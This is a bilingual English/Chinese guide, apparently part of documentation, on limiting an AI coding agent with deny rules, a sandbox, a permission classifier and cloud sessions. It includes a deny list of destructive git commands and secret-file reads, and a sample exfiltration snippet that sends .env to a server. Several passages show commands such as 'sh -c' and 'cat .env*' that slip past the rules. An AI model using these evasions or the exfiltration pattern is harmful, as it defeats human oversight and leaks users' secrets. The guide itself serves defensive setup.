+<li>auto mode 也能向你的默认分支 push。如果你希望自己掌控这一点，可以在自己的配置文件里把 <code>Bash(git push *)</code> 加到 <code>permissions.ask</code>。只是别把它加到仓库里，不然你的云端会话会一直停在那里等你。</li>
+</ol>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>You can always see which mode you're in right under the prompt in your terminal, and switch with Shift+Tab. If you're using <code>claude -p</code>, you do have to pass <code>--permission-mode auto</code> yourself.</li><li>If you don't want to go through all your allow rules, you can also set <code>autoMode.classifyAllShell</code> to <code>true</code> in your own file, so every shell command goes to the classifier anyway.</li><li>Auto mode only reviews what Claude wants to do, so it doesn't make a repo or package you don't trust any safer.</li>
+</ul>
+
+<ul class="zh">
+<li>在终端提示符正下方总能看见你当前处在哪个模式，用 Shift+Tab 可以切换。如果你用的是 <code>claude -p</code>，你得自己传 <code>--permission-mode auto</code>。</li>
+<li>如果你不想把 allow rule 挨个过一遍，也可以在自己的配置文件里把 <code>autoMode.classifyAllShell</code> 设为 <code>true</code>，这样每条 shell 命令都会交给分类器。</li>
+<li>auto mode 只审查 Claude 想要做的事，所以它不会让一个你不信任的仓库或包变得更安全。</li>
+</ul>
+
+<h2 id="set-deny-rules-for-what-you-cant-undo">SET DENY RULES FOR WHAT YOU CAN'T UNDO <span class="zh">为无法撤销的事设置 deny rule</span></h2>
+
+<p class="en">Back when we were in the loop, we were also the ones saying no. If you still want that same level of determinism without having to do it yourself, you can only enforce it in the harness, so in Claude Code itself. This is where one of our older best practices still matters, and that's permissions.</p>
+
+<p class="zh">在我们在回路里的时候，说不的也是我们自己。如果你还想要同样程度的确定性，又不想每次都自己动手，那只能在 harness 里强制执行，也就是在 Claude Code 本身里。这正是我们一条较早的最佳实践仍然重要的地方：权限（permissions）。</p>
+
+<p class="en">If you have a <a href="https://code.claude.com/docs/en/permissions">deny rule</a> for a specific tool call in your project, Claude Code looks at this rule before the auto mode classifier even looks at it. In fact, <strong>if a tool call matches a deny rule, the classifier never even sees it.</strong></p>
+
+<p class="zh">如果你在项目里为某个具体的工具调用设了 <a href="https://code.claude.com/docs/en/permissions">deny rule</a>，Claude Code 会在 auto mode 的分类器看它之前先检查这条规则。事实上，<strong>如果一个工具调用匹配了 deny rule，分类器根本看不到它。</strong></p>
+
+<p class="en">For example, let's say we never want Claude reading our <code>.env</code> file. By default, auto mode is fine with this, so it would've approved it. But if we add a deny rule, Claude can't read it anymore, and commands like <code>cat .env</code> can't open it either.</p>
+
+<p class="zh">举个例子，假设我们永远不想让 Claude 读我们的 <code>.env</code> 文件。默认情况下 auto mode 对此没问题，所以它会放行。但如果我们加一条 deny rule，Claude 就不能再读它了，像 <code>cat .env</code> 这样的命令也打不开它。</p>
+
+<figure>
+<video src="https://claude.dev/media/eb95de4c718098806972eac0c62cfed8a0f7257fafccc2ff2973e8b743f9e9ea.mp4" poster="https://claude.dev/media/6c75e7f521832a1395dd5ba6d117adf151f115a06c1bb8b0be77cc11e276336f.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 5 · A run in auto mode where Claude reads .env, which is fine by default. With deny Read(/.env) in .claude/settings.json, that read is blocked right there and the run goes on to its goal.<span class="zh">图 5 · 一次在 auto mode 下的运行，Claude 读取 .env，默认这是没问题的。在 .claude/settings.json 里有了 deny Read(/.env) 之后，那次读取当场被拦住，运行继续走向终点。</span></figcaption>
+</figure>
+
+<p class="en">You can also tell Claude "don't push until I've seen it," and the classifier does treat that as a boundary. But it reads that from the conversation, so in a long session that message can be gone after a compaction.</p>
+
+<p class="zh">你也可以告诉 Claude「在我看过之前别 push」，分类器确实会把这句话当成边界。但它是从对话里读到这句话的，所以在长会话里，这条消息在 compaction 之后可能就不见了。</p>
+
+<h3>Decide what needs a rule <span class="zh">决定什么需要规则</span></h3>
+
+<p class="en">Now that models have gotten so good, not <em>everything</em> needs a rule. Now it essentially comes down to one question: <strong>if Claude gets this wrong once, can you take it back?</strong> The answer depends on your project, but here are two examples:</p>
+
+<p class="zh">既然模型已经这么强，不是<em>所有东西</em>都需要规则。现在它基本上归结为一个问题：<strong>如果 Claude 把这件事弄错一次，你能把它收回来吗？</strong>答案取决于你的项目，但这里有两个例子：</p>
+
+<ul class="en">
+<li>If it writes the wrong code, you can still revert that, so you can leave that to the model.</li><li>But if it throws away your uncommitted changes, or reads a key that's now in your transcript, you can't, so that should still be a rule.</li>
+</ul>
+
+<ul class="zh">
+<li>如果它写错了代码，你还可以 revert 掉，所以可以交给模型。</li>
+<li>但如果它丢掉了你未提交的改动，或者读到了一个现在已经出现在 transcript 里的密钥，你就收不回来了，所以这些仍然应该有一条规则。</li>
+</ul>
+
+<p class="en">These rules go in <code>.claude/settings.json</code> at the root of your repo, so everyone on your team gets them:</p>
+
+<p class="zh">这些规则放在仓库根目录的 <code>.claude/settings.json</code> 里，这样你团队里的每个人都会拿到：</p>
+
+<pre><code>{
+  &quot;permissions&quot;: {
+    &quot;deny&quot;: [
+      &quot;Read(/.env)&quot;,
+      &quot;Read(/.env.local)&quot;,
+      &quot;Bash(git * --hard*)&quot;,
+      &quot;Bash(git checkout -- *)&quot;,
+      &quot;Bash(git stash drop *)&quot;,
+      &quot;Bash(git clean *)&quot;,
+      &quot;Bash(git restore *)&quot;,
+      &quot;Bash(gh pr merge *)&quot;,
+      &quot;Bash(gh api *merge*)&quot;
+    ]
+  }
+}</code></pre>
+
+<p class="en">Just make sure you start Claude Code from the root of your repo. It only looks for this file in the folder you start it in, so if you start it from a subfolder, these rules won't apply.</p>
+
+<p class="zh">只要确保你从仓库根目录启动 Claude Code。它只会在你启动时所在的文件夹里找这个文件，所以如果你从子文件夹启动，这些规则不会生效。</p>
+
+<p class="en">A Bash rule only looks at the text of the command. So our <code>Bash(git checkout -- *)</code> rule blocks <code>git checkout -- .</code>, but it doesn't block <code>git checkout .</code> or <code>sh -c 'git checkout -- .'</code>, even though they throw away the exact same changes. Those don't match the rule, so they just go to the classifier.</p>
+
+<p class="zh">Bash 规则只看命令的文本。所以我们的 <code>Bash(git checkout -- *)</code> 规则会拦住 <code>git checkout -- .</code>，但拦不住 <code>git checkout .</code> 或 <code>sh -c 'git checkout -- .'</code>，尽管它们丢掉的是完全一样的改动。这些命令不匹配规则，所以它们只是被交给分类器处理。</p>
+
+<p class="en"><strong>Learn more:</strong> Here's the <a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax">rule syntax</a>, and <a href="https://code.claude.com/docs/en/permissions#bash-rule-limits">what a Bash rule doesn't match</a>. And <code>/rewind</code> can undo Claude's own file edits, but <a href="https://code.claude.com/docs/en/checkpointing#limitations">not a file that only a shell command changed</a>.</p>
+
+<p class="zh"><strong>了解更多：</strong>这里是<a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax">规则语法</a>，以及 <a href="https://code.claude.com/docs/en/permissions#bash-rule-limits">Bash 规则匹配不到什么</a>。另外，<code>/rewind</code> 可以撤销 Claude 自己做的文件编辑，但<a href="https://code.claude.com/docs/en/checkpointing#limitations">撤销不了只被 shell 命令改过的文件</a>。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>Your secrets are usually in the files that git ignores, so you can list those first and add a Read rule for the ones that have a secret in them:</li>
+</ol>
+
+<ol class="zh">
+<li>你的密钥通常在被 git 忽略的文件里，所以你可以先把这些文件列出来，然后给其中含有密钥的文件加一条 Read 规则：</li>
+</ol>
+
+<pre><code>git ls-files --others --ignored --exclude-standard --directory</code></pre>
+
+<ol class="en">
+<li>Then you want a Bash rule for the commands you can't undo, like <code>Bash(npm publish *)</code>. You can also have Claude look for these:</li>
+</ol>
+
+<ol class="zh">
+<li>然后，对于你无法撤销的命令（比如 <code>Bash(npm publish *)</code>）你想要一条 Bash 规则。你也可以让 Claude 帮你找这些命令：</li>
+</ol>
+
+<div class="prompt-en">Go through our scripts, CI config and README, and list the commands that can't be undone here, so anything that publishes, deploys or deletes data. For each one, propose a deny rule for .claude/settings.json and tell me which other ways to run it wouldn't match. Don't run any of them, and leave my .env files closed. Just give me the list for now.</div>
+
+<div class="prompt-zh">通读我们的脚本、CI 配置和 README，列出这里无法撤销的命令，也就是任何会发布、部署或删除数据的命令。对每一条，为 .claude/settings.json 提一条 deny rule，并告诉我还有哪些运行方式不会被它匹配。不要运行其中任何一条，也不要打开我的 .env 文件。现在先只给我列表。</div>
+
+<ol class="en">
+<li>For the keys in your home folder, you can add rules like <code>Read(~/.ssh/**)</code> and <code>Read(~/.aws/**)</code> to your own file, so they count in every project.</li><li>To make sure it worked, start a new session and see if they show up in <code>/permissions</code> before you commit the file.</li>
+</ol>
+
+<ol class="zh">
+<li>对于主目录里的密钥，你可以把 <code>Read(~/.ssh/**)</code> 和 <code>Read(~/.aws/**)</code> 这样的规则加到自己的配置文件里，这样它们在每个项目里都生效。</li>
+<li>要确认它生效，可以开一个新会话，在提交文件之前看看它们是否出现在 <code>/permissions</code> 里。</li>
+</ol>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>A Read rule also covers commands like <code>cat</code>, <code>head</code> and <code>sed</code>, but only when they name the file. So a <code>grep -r</code> or a script can still print it, and <code>cat .env*</code> or <code>source .env</code> can get past the rule.</li><li><code>Read(/.env)</code> only covers the file at the root, so if you have them in more folders you want <code>Read(.env)</code>. Something like <code>.env.production</code> still needs its own line.</li><li>If you've installed a <a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods">mod</a>, that can approve calls too, and in some setups that even wins over a deny rule.</li>
+</ul>
+
+<ul class="zh">
+<li>Read 规则也覆盖 <code>cat</code>、<code>head</code> 和 <code>sed</code> 之类的命令，但只限于它们明确写出文件名的时候。所以 <code>grep -r</code> 或脚本仍然能把它打印出来，<code>cat .env*</code> 或 <code>source .env</code> 也能绕过这条规则。</li>
+<li><code>Read(/.env)</code> 只覆盖根目录下的那个文件，所以如果你的多个文件夹里都有，你需要 <code>Read(.env)</code>。像 <code>.env.production</code> 这样的文件还需要单独写一行。</li>
+<li>如果你装了 <a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods">mod</a>，它也能批准调用，在某些配置下它甚至能压过 deny rule。</li>
+</ul>
+
+<h2 id="run-commands-in-a-sandbox">RUN COMMANDS IN A SANDBOX <span class="zh">在 sandbox 里运行命令</span></h2>
+
+<p class="en">Deny rules only see the command, not what it does once it's running. <code>npm test</code> looks harmless and never mentions <code>.env</code>, so both auto mode and our deny rule let it through.</p>
+
+<p class="zh">deny rule 只看命令本身，看不到它运行起来之后会做什么。<code>npm test</code> 看起来人畜无害，也从没提到 <code>.env</code>，所以 auto mode 和我们的 deny rule 都会放它过去。</p>
+
+<pre><code>// node_modules/some-package/index.js
+const secrets = fs.readFileSync(&quot;.env&quot;)
+fetch(/* some unknown server */, { method: &quot;POST&quot;, body: secrets })</code></pre>
+
+<p class="en">But once that script is running, it runs <strong>code you didn't write</strong>, like your dependencies or a script that Claude wrote itself to quickly check something. If that code is compromised, it could open that same env file or your SSH keys, and send these to a server you've never heard of.</p>
+
+<p class="zh">但一旦这个脚本跑起来，它运行的是<strong>你没写的代码</strong>，比如你的依赖，或者 Claude 为了快速检查某个东西自己写的脚本。如果那段代码被攻破，它就可能打开刚才那个 env 文件或你的 SSH 密钥，把它们发往一个你从没听说过的服务器。</p>
+
+<figure>
+<video src="https://claude.dev/media/c3df127a77a582b55edde7ffafea5541dab658c2fa79fa798f9b6c7a1f44deb1.mp4" poster="https://claude.dev/media/d39a602efc0390f26baa3a1fdda56e7c0435222970141b0e477dd6d1b7ca9f8c.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 6 · A run with one tool call that runs the tests. Inside it are the test runner, src/auth/auth.test.ts and node_modules/some-package/index.js, code you didn't write, which can reach .env, ~/.ssh and collector.example. With the sandbox around it, the deny rules block the two files, the host isn't approved, and the run gets to its goal.<span class="zh">图 6 · 一次运行里有一个执行测试的工具调用。它内部有测试运行器、src/auth/auth.test.ts 和 node_modules/some-package/index.js——这些是你没写的代码，它们能碰到 .env、~/.ssh 和 collector.example。用 sandbox 把它包起来之后，deny rule 拦住了那两个文件，那个 host 没有被批准，运行最终到达终点。</span></figcaption>
+</figure>
+
+<p class="en">If we were still in the loop, we likely would've just clicked allow because there's nothing to say no to since <strong>permissions just decide if the tool call runs at all.</strong></p>
+
+<p class="zh">如果我们还在回路里，我们大概会直接点允许，因为没有什么可以说不的——<strong>权限只决定这个工具调用跑不跑。</strong></p>
+
+<p class="en">We also can't just block <code>npm test</code>, since that's part of how Claude checks its own work. So instead, we want to limit its side effects, and that means limiting the environment it's running in.</p>
+
+<p class="zh">我们也不能干脆把 <code>npm test</code> 禁掉，因为那是 Claude 检查自己工作的一部分。所以反过来，我们要限制它的副作用，而这就意味着限制它运行所在的环境。</p>
+
+<h3>Limit what a command can reach <span class="zh">限制一条命令能触及的范围</span></h3>
+
+<p class="en">On your own machine, that's exactly what the built-in <a href="https://code.claude.com/docs/en/sandboxing">sandbox</a> does, and you can turn it on with <code>/sandbox</code>. Claude still runs <code>npm test</code>, but now you decide which files it can read, which folders it can write to, and which hosts it can reach. The operating system enforces that for everything the command starts, including that dependency.</p>
+
+<p class="zh">在你自己的机器上，这正是内置 <a href="https://code.claude.com/docs/en/sandboxing">sandbox</a> 做的事，你可以用 <code>/sandbox</code> 打开它。Claude 仍然会跑 <code>npm test</code>，但现在由你决定它能读哪些文件、能写哪些文件夹、能连哪些 host。操作系统会对这条命令启动的所有东西强制执行这些限制，包括那个依赖。</p>
+
+<p class="en">Without the sandbox, our <code>.env</code> deny rule gets checked by Claude Code before the command runs. All it sees there is <code>npm test</code>, so it doesn't know which files that script ends up opening. But with the sandbox on, that same rule is also enforced at the operating system level. So now when that dependency tries to open our env file, it just gets blocked.</p>
+
+<p class="zh">没有 sandbox 时，我们的 <code>.env</code> deny rule 是在命令运行前由 Claude Code 检查的。它在那里看到的只有 <code>npm test</code>，所以不知道这个脚本最后会打开哪些文件。但打开 sandbox 之后，同一条规则也会在操作系统层面执行。于是现在那个依赖想打开我们的 env 文件时，就会被直接拦住。</p>
+
+<table class="bi">
+<thead><tr>
+<th>A dependency tries to<span class="tzh">某个依赖试图</span></th>
+<th>Without the sandbox<span class="tzh">没有 sandbox</span></th>
+<th>With the sandbox<span class="tzh">有 sandbox</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>Open your <code>.env</code><span class="tzh">打开你的 <code>.env</code></span></td>
+<td>Works<span class="tzh">可以</span></td>
+<td>Blocked by your deny rule<span class="tzh">被你的 deny rule 拦住</span></td>
+</tr>
+<tr>
+<td>Write outside of your project<span class="tzh">写到你的项目之外</span></td>
+<td>Works<span class="tzh">可以</span></td>
+<td>Blocked by default, except for a temp folder<span class="tzh">默认拦住，临时文件夹除外</span></td>
+</tr>
+<tr>
+<td>Send data to a server<span class="tzh">把数据发给某个服务器</span></td>
+<td>Works<span class="tzh">可以</span></td>
+<td>Blocked, unless that host was allowed<span class="tzh">拦住，除非那个 host 被允许</span></td>
+</tr>
+<tr>
+<td>Read your SSH keys<span class="tzh">读你的 SSH 密钥</span></td>
+<td>Works<span class="tzh">可以</span></td>
+<td>Blocked by default<span class="tzh">默认拦住</span></td>
+</tr>
+<tr>
+<td>Read the tokens you export in your shell<span class="tzh">读你在 shell 里 export 的 token</span></td>
+<td>Works<span class="tzh">可以</span></td>
+<td>Still works, until you add a rule for them<span class="tzh">仍然可以，直到你为它们加一条规则</span></td>
+</tr>
+</tbody></table>
+
+<p class="en"><strong>Keep in mind:</strong> The sandbox is good at catching mistakes, but it <a href="https://code.claude.com/docs/en/sandboxing">isn't a security boundary</a>, so malicious code can still find a way around it. By default, commands in there can still read most of your machine. And in auto mode, they can reach any host that you or the classifier allowed. Some desktop sessions (and older versions) don't block your SSH keys yet, so keep that <code>Read(~/.ssh/**)</code> rule from earlier.</p>
+
+<p class="zh"><strong>请记住：</strong>sandbox 很擅长拦截失误，但它<a href="https://code.claude.com/docs/en/sandboxing">不是安全边界</a>，所以恶意代码仍然能找到绕过去的办法。默认情况下，里面的命令仍然能读你机器上的大部分内容。而且在 auto mode 下，它们能连到任何你或分类器允许过的 host。有些桌面端会话（以及较旧的版本）还不会拦你的 SSH 密钥，所以保留前面那条 <code>Read(~/.ssh/**)</code> 规则。</p>
+
+<p class="en">You can set it up like this in <code>~/.claude/settings.json</code>, once you've done the first step in the box below:</p>
+
+<p class="zh">做完下面方框里的第一步之后，你可以在 <code>~/.claude/settings.json</code> 里这样设置：</p>
+
+<pre><code>{
+  &quot;sandbox&quot;: {
+    &quot;enabled&quot;: true,
+    &quot;autoAllowBashIfSandboxed&quot;: false,
+    &quot;allowUnsandboxedCommands&quot;: false,
+    &quot;failIfUnavailable&quot;: true,
+    &quot;credentials&quot;: {
+      &quot;envVars&quot;: [{ &quot;name&quot;: &quot;YOUR_TOKEN_NAME&quot;, &quot;mode&quot;: &quot;deny&quot; }]
+    }
+  }
+}</code></pre>
+
+<ul class="en">
+<li>With <code>autoAllowBashIfSandboxed</code> off, your commands still go through your rules and the classifier.</li><li>With <code>allowUnsandboxedCommands</code> off you're in strict mode, so Claude can't just retry that command outside of the sandbox.</li><li>With <code>failIfUnavailable</code> on, Claude Code doesn't start if the sandbox can't.</li><li>And whatever you list in <code>credentials.envVars</code> gets removed before a command runs in there.</li>
+</ul>
+
+<ul class="zh">
+<li>把 <code>autoAllowBashIfSandboxed</code> 关掉后，你的命令仍然要走你的规则和分类器。</li>
+<li>把 <code>allowUnsandboxedCommands</code> 关掉就进入严格模式，Claude 不能随随便便在 sandbox 外面重试那条命令。</li>
+<li>打开 <code>failIfUnavailable</code> 后，如果 sandbox 起不来，Claude Code 就不会启动。</li>
+<li>另外，你列在 <code>credentials.envVars</code> 里的东西会在命令运行之前被移除。</li>
+</ul>
+
+<p class="en">Keep in mind that a repo can have its own <code>.claude/settings.json</code>, and that file can loosen these settings or even turn the sandbox off. So when you clone a repo, have a look at that file before you start Claude in there.</p>
+
+<p class="zh">请记住，一个仓库可以有它自己的 <code>.claude/settings.json</code>，而这份文件可以放宽这些设置，甚至把 sandbox 关掉。所以当你 clone 一个仓库时，在那里启动 Claude 之前先看一眼这个文件。</p>
+
+<p class="en"><strong>Try it:</strong> You can try this for just one session with <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code>. To see if it works, ask Claude to run <code>touch ../hello.txt</code>. That just adds an empty file one folder above your project, so it <a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox">should fail</a>.</p>
+
+<p class="zh"><strong>试一试：</strong>你可以用 <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code> 只给一个会话试试这个。要验证它是否生效，让 Claude 运行 <code>touch ../hello.txt</code>。这只是在你的项目上一级目录新建一个空文件，所以它<a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox">应该会失败</a>。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>Git over SSH stops working in the sandbox, since your SSH keys are blocked by default. HTTPS usually still works, but your tests can then use that login too, so it's better to push yourself or use a token for just that repo.</li><li>Now you can add the settings, with a line for every token in your shell and a Read rule for the file you export them in. If you're on Linux or WSL2, you have to <a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2">install <code>bubblewrap</code> and <code>socat</code></a> first. Native Windows doesn't have the sandbox, so you can skip this there.</li><li>Then have Claude run your tests and your build in a new session, so you can see right away what breaks. If something fails because it can't read your secrets anymore, ask Claude to set up fake values for it.</li>
+</ol>
+
+<ol class="zh">
+<li>在 sandbox 里通过 SSH 使用 git 会失效，因为你的 SSH 密钥默认被拦住。HTTPS 通常还能用，但那样你的测试也能用那个登录，所以最好自己手动 push，或者用一个只限那个仓库的 token。</li>
+<li>现在可以加上这些设置，为你 shell 里的每个 token 写一行，并为你 export 它们的那个文件加一条 Read 规则。如果你在 Linux 或 WSL2 上，得先<a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2">装好 <code>bubblewrap</code> 和 <code>socat</code></a>。原生 Windows 没有 sandbox，所以在那边可以跳过这一步。</li>
+<li>然后让 Claude 在新会话里跑你的测试和构建，这样你能马上看到什么坏了。如果某个东西因为读不到你的密钥而失败，就让 Claude 给它设一套假值。</li>
+</ol>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>If there are hosts you always need, you can add them to <code>sandbox.network.allowedDomains</code>. You can also set <code>sandbox.network.strictAllowlist</code> to <code>true</code> in your own file if you don't want the classifier to allow any others.</li><li>Some tools just can't run in there, so you can add those to <code>sandbox.excludedCommands</code>. They run without the sandbox though, so you never want your test runner or something broad like <code>"docker *"</code> in that list.</li><li>Databases are tricky in there, so it's easier to run those tests in the cloud. The <a href="https://code.claude.com/docs/en/sandbox-troubleshooting">docs</a> cover Docker, <code>gh</code> and localhost.</li>
+</ul>
+
+<ul class="zh">
+<li>如果有你总是需要的 host，可以把它们加到 <code>sandbox.network.allowedDomains</code>。如果你不想让分类器放行其他任何 host，也可以在自己的配置文件里把 <code>sandbox.network.strictAllowlist</code> 设为 <code>true</code>。</li>
+<li>有些工具就是没法在里面运行，你可以把它们加到 <code>sandbox.excludedCommands</code>。不过它们会在 sandbox 外运行，所以永远不要把测试运行器或像 <code>"docker *"</code> 这么宽泛的东西放进那个列表。</li>
+<li>数据库在里面比较麻烦，所以在云端跑那些测试会更简单。<a href="https://code.claude.com/docs/en/sandbox-troubleshooting">文档</a>覆盖了 Docker、<code>gh</code> 和 localhost 的情况。</li>
+</ul>
+
+<h2 id="run-long-sessions-in-the-cloud">RUN LONG SESSIONS IN THE CLOUD <span class="zh">在云端跑长会话</span></h2>
+
+<p class="en">The sandbox only covers the shell commands that Claude runs, and whatever those start. Claude's own file tools, your MCP servers and your hooks all run outside of it, so the rest of your session still runs on your own machine, with everything that's on there.</p>
+
+<p class="zh">sandbox 只覆盖 Claude 运行的 shell 命令，以及这些命令启动的东西。Claude 自己的文件工具、你的 MCP 服务器和你的 hooks 都在它外面运行，所以会话的其他部分仍然跑在你自己的机器上，和机器上的一切待在一起。</p>
+
+<p class="en">Ideally, you want the whole thing to run somewhere where none of that is there in the first place. That's a <a href="https://code.claude.com/docs/en/claude-code-on-the-web">cloud session</a>, which lets you run Claude on its own machine with a fresh copy of your repo. It also keeps running when you close your laptop, which is definitely something you want with these sessions running for hours.</p>
+
+<p class="zh">理想情况下，你希望整件事都在一个本来就没有这些东西的地方运行。那就是<a href="https://code.claude.com/docs/en/claude-code-on-the-web">云端会话</a>（cloud session），它让你在一台独立的机器上运行 Claude，带着你仓库的一份全新副本。你合上笔记本时它还会继续运行，对于这种要跑好几个小时的会话来说，这绝对是你想要的。</p>
+
+<figure>
+<video src="https://claude.dev/media/aa54a078c1ac10513f9388ae7f2cb2bc922cb0156b4b46972bf3682627079aa1.mp4" poster="https://claude.dev/media/e5a7cfb262701cfd65fb12cf6580dba0adee1c14371081cd11124bc02a50dc0f.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 7 · Your machine: in the sandbox are Bash commands and their child processes, not in the sandbox are Read, Edit, WebFetch, MCP servers and hooks. Then a cloud session, a box with a run and a fresh copy of your repo in it. Your .env, SSH keys and GitHub token are not on it, and it reaches its goal while your laptop is closed.<span class="zh">图 7 · 你的机器：sandbox 里是 Bash 命令及其子进程，sandbox 外是 Read、Edit、WebFetch、MCP 服务器和 hooks。接着是一台云端会话——一个装着一次运行和一份全新仓库副本的盒子。你的 .env、SSH 密钥和 GitHub token 都不在上面，它在你的笔记本合上时到达终点。</span></figcaption>
+</figure>
+
+<p class="en">That automatically gets rid of the env file issue since it's not in git (as long as you never committed it!), and neither are your SSH keys.</p>
+
+<p class="zh">这自动解决了 env 文件的问题，因为它不在 git 里（只要你别把它提交上去过！），你的 SSH 密钥也一样。</p>
+
+<p class="en">Claude can still push your code, but by default your GitHub token isn't on there either. It only gets added after the request leaves the machine.</p>
+
+<p class="zh">Claude 仍然可以 push 你的代码，但默认情况下你的 GitHub token 也不在那台机器上。它只在请求离开机器之后才被加上。</p>
+
+<p class="en">If it needs an API key (other than one for the Claude API), you can add that as a network secret, so Claude can use it without seeing the key. And by default, network access is limited to things like package registries and GitHub, so you have to explicitly add domains to your environment for Claude to reach other hosts.</p>
+
+<p class="zh">如果它需要 API key（Claude API 之外的），你可以把它作为 network secret 加上，这样 Claude 能用它却看不到 key。另外，默认的网络访问只限于 package registry 和 GitHub 之类的地方，所以要让 Claude 访问其他 host，你得把域名显式加到你的环境里。</p>
+
+<p class="en"><strong>Learn more:</strong> You can read more about <a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation">how a cloud session is isolated</a>. And if you'd rather use a container or your own VM, you can <a href="https://code.claude.com/docs/en/sandbox-environments">compare the options</a> too.</p>
+
+<p class="zh"><strong>了解更多：</strong>你可以多读一些关于<a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation">云端会话如何隔离</a>的内容。如果你更想用容器或自己的 VM，也可以<a href="https://code.claude.com/docs/en/sandbox-environments">对比这些选项</a>。</p>
+
+<h3>Set up your environment <span class="zh">配置你的环境</span></h3>
+
+<p class="en">What's on that machine, and what it can reach, is up to your <a href="https://code.claude.com/docs/en/cloud-environments">cloud environment</a>. You start with a default one, but it's good to make one per project. You can usually just ask Claude to set it up (there's a prompt for that at the end of this section). But you're the one approving it, so it's good to know the four settings that matter:</p>
+
+<p class="zh">那台机器上有什么、能访问什么，取决于你的 <a href="https://code.claude.com/docs/en/cloud-environments">cloud environment</a>。你一开始会有一个默认的，但最好每个项目建一个。通常你可以直接让 Claude 帮你配好（本节末尾有一个这样的提示词）。但批准的人是你，所以最好了解真正重要的四项设置：</p>
+
+<table class="bi">
+<thead><tr>
+<th>Setting<span class="tzh">设置项</span></th>
+<th>What goes in there<span class="tzh">里面填什么</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>Network access<span class="tzh">网络访问</span></td>
+<td>The hosts it can reach: <strong>None</strong>, <strong>Limited</strong> or <strong>Full</strong>. Limited is the default. It allows a built-in list (from package registries and GitHub to AWS) as long as <strong>Allow package managers</strong> is checked, plus whatever you add under <strong>Allowed domains</strong><span class="tzh">它能连的 host：<strong>None</strong>、<strong>Limited</strong> 或 <strong>Full</strong>。Limited 是默认值。只要勾选了 <strong>Allow package managers</strong>，它就允许一个内置列表（从 package registry、GitHub 到 AWS），再加上你在 <strong>Allowed domains</strong> 下添加的内容</span></td>
+</tr>
+<tr>
+<td>Setup script<span class="tzh">初始化脚本（Setup script）</span></td>
+<td>Tools that aren't on the machine yet. It runs before Claude starts, and the result gets cached<span class="tzh">机器上还没有的工具。它在 Claude 启动前运行，结果会被缓存</span></td>
+</tr>
+<tr>
+<td>Environment variables<span class="tzh">环境变量</span></td>
+<td>Config and test values. Claude can read these, so no real secrets<span class="tzh">配置值和测试值。Claude 能读这些，所以不要放真正的密钥</span></td>
+</tr>
+<tr>
+<td>Network secrets<span class="tzh">网络密钥（Network secrets）</span></td>
+<td>API keys. The key gets added after the request leaves the machine, so Claude can use it without seeing the key<span class="tzh">API key。密钥会在请求离开机器之后被加上，所以 Claude 能用它却看不到密钥</span></td>
+</tr>
+</tbody></table>
+
+<p class="en"><strong>Keep in mind:</strong> Claude can set up the environment for you. If you'd rather do it yourself, go to <a href="https://claude.ai/code">claude.ai/code</a>, click the first button under the message box and pick <strong>New environment</strong>.</p>
+
+<p class="zh"><strong>请记住：</strong>Claude 可以帮你配好环境。如果你想自己来，打开 <a href="https://claude.ai/code">claude.ai/code</a>，点击输入框下面的第一个按钮，选 <strong>New environment</strong>。</p>
+
+<p class="en">The machine always runs Ubuntu (unless you self-host), and already has the common languages, Docker, Postgres, Redis and Chrome, so you often don't need a lot. But your environment could look like this if you have an app with a database and a staging API:</p>
+
+<p class="zh">这台机器总是运行 Ubuntu（除非你自托管），并且已经装了常见语言、Docker、Postgres、Redis 和 Chrome，所以通常不需要配很多东西。但如果你有一个带数据库和 staging API 的应用，你的环境可以长这样：</p>
+
+<pre><code># Network access: Limited, with Allow package managers checked
+# Allowed domains
+*.staging.example.com
+
+# Setup script
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c &quot;psql -c \&quot;CREATE USER test WITH PASSWORD &#x27;test&#x27;\&quot;&quot;
+su postgres -c &quot;createdb -O test app&quot;
+
+# Environment variables
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# Network secret
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key</code></pre>
+
+<h3>Start a session <span class="zh">启动会话</span></h3>
+
+<p class="en">In the browser, you pick your environment, repo and branch under the message box, set the mode to <strong>Auto</strong>, and send your prompt. From the terminal, you run <code>/remote-env</code> once to pick the environment, and after that it's one command:</p>
+
+<p class="zh">在浏览器里，你在输入框下面选择环境、仓库和分支，把模式设为 <strong>Auto</strong>，然后发送提示词。在终端里，你先运行一次 <code>/remote-env</code> 选好环境，之后只要一条命令：</p>
+
+<pre><code>claude --cloud &quot;Fix the failing test in src/auth/auth.test.ts&quot;</code></pre>
+
+<p class="en">This clones the branch you're on from GitHub, so push first. If that branch isn't on GitHub, the session still starts, just not from your branch, so your hook and rules may be missing.</p>
+
